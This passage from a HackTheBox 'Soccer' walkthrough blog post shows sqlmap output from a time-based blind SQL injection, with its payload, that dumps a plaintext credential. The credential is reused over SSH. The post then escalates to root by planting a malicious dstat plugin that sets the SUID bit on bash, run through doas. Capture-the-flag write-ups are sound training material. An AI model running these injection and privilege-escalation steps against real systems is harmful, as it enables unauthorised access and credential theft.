+[09:55:47] [INFO] adjusting time delay to 2 seconds due to good response times
+accounts
+Database: soccer_db
+[1 table]
++----------+
+| accounts |
++----------+
+
+[09:57:10] [INFO] fetched data logged to text files under '/home/ribeirin/.local/share/sqlmap/output/localhost'
+
+[*] ending @ 09:57:10 /2026-10-19/</code></pre>
+
+                <p>Then the dump of the interesting columns:</p>
+
+                <pre><code>[soccer] sqlmap -u "http://localhost:8081/?id=1" --batch -D soccer_db -T accounts -C username,password --hex --dump
+        ___
+       __H__
+ ___ ___[.]_____ ___ ___  {1.10.6#pip}
+|_ -| . [,]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 10:39:41 /2026-10-19/
+
+[10:39:41] [INFO] resuming back-end DBMS 'mysql'
+[10:39:41] [INFO] testing connection to the target URL
+[10:39:42] [WARNING] turning off pre-connect mechanism because of incompatible server ('SimpleHTTP/0.6 Python/3.12.3')
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: id (GET)
+    Type: time-based blind
+    Title: MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1 AND (SELECT 6754 FROM (SELECT(SLEEP(5)))eFGW)
+---
+[10:39:42] [INFO] the back-end DBMS is MySQL
+back-end DBMS: MySQL &gt;= 5.0.12
+[10:39:42] [INFO] fetching entries of column(s) 'password,username' for table 'accounts' in database 'soccer_db'
+[10:39:42] [INFO] fetching number of column(s) 'password,username' entries for table 'accounts' in database 'soccer_db'
+[10:39:42] [WARNING] time-based comparison requires larger statistical model, please wait.............................. (done)
+[10:40:00] [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+do you want sqlmap to try to optimize value(s) for DBMS delay responses (option '--time-sec')? [Y/n] Y
+3
+[10:40:20] [INFO] adjusting time delay to 2 seconds due to good response times
+[10:40:25] [INFO] retrieved: 1
+[10:40:25] [WARNING] (case) time-based comparison requires reset of statistical model, please wait.............................. (done)
+506C61796
+[10:41:54] [ERROR] invalid character detected. retrying..
+[10:41:54] [WARNING] increasing time delay to 3 seconds
+5724F6
+[10:43:07] [ERROR] invalid character detected. retrying..
+[10:43:07] [WARNING] increasing time delay to 4 seconds
+6
+[10:43:26] [ERROR] invalid character detected. retrying..
+[10:43:26] [WARNING] increasing time delay to 5 seconds
+7468654D6174636832303
+[10:48:44] [ERROR] invalid character detected. retrying..
+[10:48:44] [WARNING] increasing time delay to 6 seconds
+232
+[10:49:41] [ERROR] invalid character detected. retrying..
+[10:49:41] [WARNING] increasing time delay to 7 seconds
+[10:49:44] [INFO] retrieved: PlayerOftheMatch2022
+[10:52:58] [INFO] retrieved: player
+Database: soccer_db
+Table: accounts
+[1 entry]
++----------+----------------------+
+| username | password             |
++----------+----------------------+
+| player   | PlayerOftheMatch2022 |
++----------+----------------------+
+
+[10:52:58] [INFO] table 'soccer_db.accounts' dumped to CSV file '/home/ribeirin/.local/share/sqlmap/output/localhost/dump/soccer_db/accounts.csv'
+[10:52:58] [INFO] fetched data logged to text files under '/home/ribeirin/.local/share/sqlmap/output/localhost'
+
+[*] ending @ 10:52:58 /2026-10-19/</code></pre>
+
+                <p>The password is stored in plaintext. Oddly, the account I had registered was not in the table, but the credential was the interesting part, and <code>player</code> is also a local user on the box. The same password works over SSH, and <code>user.txt</code> is in the home directory:</p>
+
+                <pre><code>[soccer] ssh player@soccer.htb
+player@soccer.htb's password:
+Welcome to Ubuntu 20.04.5 LTS (GNU/Linux 5.4.0-135-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Mon Oct 19 13:54:33 UTC 2026
+
+  System load:           0.16
+  Usage of /:            70.1% of 3.84GB
+  Memory usage:          20%
+  Swap usage:            0%
+  Processes:             227
+  Users logged in:       0
+  IPv4 address for eth0: 10.129.85.93
+  IPv6 address for eth0: dead:beef::a0de:adff:fe0b:3bd9
+
+
+0 updates can be applied immediately.
+
+
+The list of available updates is more than a week old.
+To check for new updates run: sudo apt update
+
+Last login: Tue Dec 13 07:29:10 2022 from 10.10.14.19
+player@soccer:~$ ll
+total 28
+drwxr-xr-x 3 player player 4096 Nov 28  2022 ./
+drwxr-xr-x 3 root   root   4096 Nov 17  2022 ../
+lrwxrwxrwx 1 root   root      9 Nov 17  2022 .bash_history -&gt; /dev/null
+-rw-r--r-- 1 player player  220 Feb 25  2020 .bash_logout
+-rw-r--r-- 1 player player 3771 Feb 25  2020 .bashrc
+drwx------ 2 player player 4096 Nov 17  2022 .cache/
+-rw-r--r-- 1 player player  807 Feb 25  2020 .profile
+lrwxrwxrwx 1 root   root      9 Nov 17  2022 .viminfo -&gt; /dev/null
+-rw-r----- 1 root   player   33 Oct 19 12:21 user.txt
+player@soccer:~$</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>player to root: doas and a dstat plugin</h3>
+
+                <p>Among the SUID binaries one is not standard Ubuntu: <code>doas</code>, the OpenBSD alternative to <code>sudo</code>, installed under <code>/usr/local</code>:</p>
+
+                <pre><code>player@soccer:~$ find / -perm /4000 2&gt;/dev/null | xargs ls -la
+-rwsr-xr-x 1 root   root             85064 Mar 14  2022 /snap/core20/1695/usr/bin/chfn
+-rwsr-xr-x 1 root   root             53040 Mar 14  2022 /snap/core20/1695/usr/bin/chsh
+-rwsr-xr-x 1 root   root             88464 Mar 14  2022 /snap/core20/1695/usr/bin/gpasswd
+-rwsr-xr-x 1 root   root             55528 Feb  7  2022 /snap/core20/1695/usr/bin/mount
+-rwsr-xr-x 1 root   root             44784 Mar 14  2022 /snap/core20/1695/usr/bin/newgrp
+-rwsr-xr-x 1 root   root             68208 Mar 14  2022 /snap/core20/1695/usr/bin/passwd
+-rwsr-xr-x 1 root   root             67816 Feb  7  2022 /snap/core20/1695/usr/bin/su
+-rwsr-xr-x 1 root   root            166056 Jan 19  2021 /snap/core20/1695/usr/bin/sudo
+-rwsr-xr-x 1 root   root             39144 Feb  7  2022 /snap/core20/1695/usr/bin/umount
+-rwsr-xr-- 1 root   systemd-resolve  51344 Oct 25  2022 /snap/core20/1695/usr/lib/dbus-1.0/dbus-daemon-launch-helper
+-rwsr-xr-x 1 root   root            473576 Mar 30  2022 /snap/core20/1695/usr/lib/openssh/ssh-keysign
+-rwsr-xr-x 1 root   root            123560 Nov 25  2022 /snap/snapd/17883/usr/lib/snapd/snap-confine
+-rwsr-sr-x 1 daemon daemon           55560 Nov 12  2018 /usr/bin/at
+-rwsr-xr-x 1 root   root             85064 Nov 29  2022 /usr/bin/chfn
+-rwsr-xr-x 1 root   root             53040 Nov 29  2022 /usr/bin/chsh
+-rwsr-xr-x 1 root   root             39144 Mar  7  2020 /usr/bin/fusermount
+-rwsr-xr-x 1 root   root             88464 Nov 29  2022 /usr/bin/gpasswd
+-rwsr-xr-x 1 root   root             55528 Feb  7  2022 /usr/bin/mount
+-rwsr-xr-x 1 root   root             44784 Nov 29  2022 /usr/bin/newgrp
+-rwsr-xr-x 1 root   root             68208 Nov 29  2022 /usr/bin/passwd
+-rwsr-xr-x 1 root   root             67816 Feb  7  2022 /usr/bin/su
+-rwsr-xr-x 1 root   root            166056 Jan 19  2021 /usr/bin/sudo
+-rwsr-xr-x 1 root   root             39144 Feb  7  2022 /usr/bin/umount
+-rwsr-xr-- 1 root   messagebus       51344 Oct 25  2022 /usr/lib/dbus-1.0/dbus-daemon-launch-helper
+-rwsr-xr-x 1 root   root             14488 Jul  8  2019 /usr/lib/eject/dmcrypt-get-device
+-rwsr-xr-x 1 root   root            473576 Mar 30  2022 /usr/lib/openssh/ssh-keysign
+-rwsr-xr-x 1 root   root             22840 Feb 21  2022 /usr/lib/policykit-1/polkit-agent-helper-1
+-rwsr-xr-x 1 root   root            142792 Nov 28  2022 /usr/lib/snapd/snap-confine
+-rwsr-xr-x 1 root   root             42224 Nov 17  2022 /usr/local/bin/doas</code></pre>
+
+                <p>Its config lives next to it in <code>/usr/local/etc</code>, and it lets <code>player</code> run exactly one command as root without a password:</p>
+
+                <pre><code>player@soccer:~$ find / -type f -name "doas.conf" 2&gt;/dev/null
+/usr/local/etc/doas.conf
+player@soccer:~$ cat /usr/local/etc/doas.conf
+permit nopass player as root cmd /usr/bin/dstat
+
+player@soccer:~$ doas -u root ls -la
+doas: Operation not permitted
+player@soccer:~$ doas -u root /usr/bin/dstat
+You did not select any stats, using -cdngy by default.
+--total-cpu-usage-- -dsk/total- -net/total- ---paging-- ---system--
+usr sys idl wai stl| read  writ| recv  send|  in   out | int   csw
+  1   0  99   0   0| 113k   34k|   0     0 |   0     0 | 281   519
+  0   0 100   0   0|   0     0 | 686B 1066B|   0     0 | 290   523
+  1   0  99   0   0|   0     0 | 264B  436B|   0     0 | 252   477
+  1   0  99   0   0|   0     0 | 186B  342B|   0     0 | 273   507
+  0   0 100   0   0|   0     0 | 126B  342B|   0     0 | 249   463 :
+  0   0  99   0   0|   0     0 | 354B  444B|   0     0 | 288   505 :
+  1   0  99   0   0|   0    52k| 288B  444B|   0     0 | 243   480 id
+
+  1   0  99   0   0|   0     0 | 696B  656B|   0     0 | 249   477 ^C</code></pre>
+
+                <p><code>dstat</code> is a Python tool with a plugin system: running <code>dstat --foo</code> makes it look for a file called <code>dstat_foo.py</code> in its plugin directories, one of which is <code>/usr/local/share/dstat/</code>, and execute it inside its own process. That directory is writable by <code>player</code>, so any Python dropped there runs as root as soon as I ask <code>dstat</code> to load it through <code>doas</code> (<a href="https://gtfobins.github.io/gtfobins/dstat/">GTFOBins</a> documents the same technique). My plugin just makes <code>bash</code> SUID. Before running it, <code>bash</code> has no SUID bit, and <code>dstat --list</code> already picks up the new plugin:</p>
+
+                <pre><code>player@soccer:~$ find / -type d -name dstat 2&gt;/dev/null
+/usr/share/doc/dstat
+/usr/share/dstat
+/usr/local/share/dstat
+player@soccer:~$
+player@soccer:~$ nano /usr/local/share/dstat/dstat_exploit.py
+player@soccer:~$ cat /usr/local/share/dstat/dstat_exploit.py
+import os
+
+os.system('chmod +s /usr/bin/bash')
+player@soccer:~$ ls -la /usr/bin/bas
+base32    base64    basename  bash      bashbug
+player@soccer:~$ ls -la /usr/bin/bas
+base32    base64    basename  bash      bashbug
+player@soccer:~$ ls -la /usr/bin/bash
+-rwxr-xr-x 1 root root 1183448 Apr 18  2022 /usr/bin/bash
+player@soccer:~$ doas -u root /usr/bin/dstat --list | grep exploit
+	exploit</code></pre>
+
+                <p>Loading it complains that the file does not define a <code>dstat_plugin</code> class, but that check happens after the module code has already run, so the error is irrelevant. The plugin file is owned by <code>player</code> and <code>bash</code> now carries the SUID bit:</p>
+
+                <pre><code>player@soccer:~$ doas -u root /usr/bin/dstat --exploit
+/usr/bin/dstat:2619: DeprecationWarning: the imp module is deprecated in favour of importlib; see the module's documentation for alternative uses
+  import imp
+Module dstat_exploit failed to load. (name 'dstat_plugin' is not defined)
+None of the stats you selected are available.
+player@soccer:~$ ls -la /usr/local/share/dstat/dstat_exploit.py
+-rw-rw-r-- 1 player player 47 Oct 19 14:01 /usr/local/share/dstat/dstat_exploit.py
+player@soccer:~$ ls -la /usr/bin/bash
+-rwsr-sr-x 1 root root 1183448 Apr 18  2022 /usr/bin/bash
+player@soccer:~$</code></pre>
+
+                <p>With the SUID bit set, <code>bash -p</code> keeps the root euid, and <code>root.txt</code> is in <code>/root</code>:</p>
+
+                <pre><code>player@soccer:~$ bash -p
+bash-5.0# id
+uid=1001(player) gid=1001(player) euid=0(root) egid=0(root) groups=0(root),1001(player)
+bash-5.0# ls -la /root
+total 68
+drwx------ 10 root root 4096 Oct 19 12:21 .
+drwxr-xr-x 21 root root 4096 Dec  1  2022 ..
+lrwxrwxrwx  1 root root    9 Nov 17  2022 .bash_history -&gt; /dev/null
+-rw-r--r--  1 root root 3106 Dec  5  2019 .bashrc
+drwx------  2 root root 4096 Nov 22  2022 .cache
+drwxr-xr-x  3 root root 4096 Nov 22  2022 .local
+lrwxrwxrwx  1 root root    9 Nov 17  2022 .mysql_history -&gt; /dev/null
+drwxr-xr-x  4 root root 4096 Nov 17  2022 .npm
+drwxr-xr-x  5 root root 4096 Oct 19 12:20 .pm2
+-rw-r--r--  1 root root  161 Dec  5  2019 .profile
+drwx------  2 root root 4096 Nov 17  2022 .ssh
+drwxr-xr-x  2 root root 4096 Nov 29  2022 .vim
+-rw-------  1 root root 8944 Dec 13  2022 .viminfo
+drwxr-xr-x  5 root root 4096 Dec 12  2022 app
+-rw-r-----  1 root root   33 Oct 19 12:21 root.txt
+-rw-r--r--  1 root root   49 Nov 19  2022 run.sql
+drwx------  3 root root 4096 Nov 17  2022 snap
+bash-5.0#</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Soccer</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
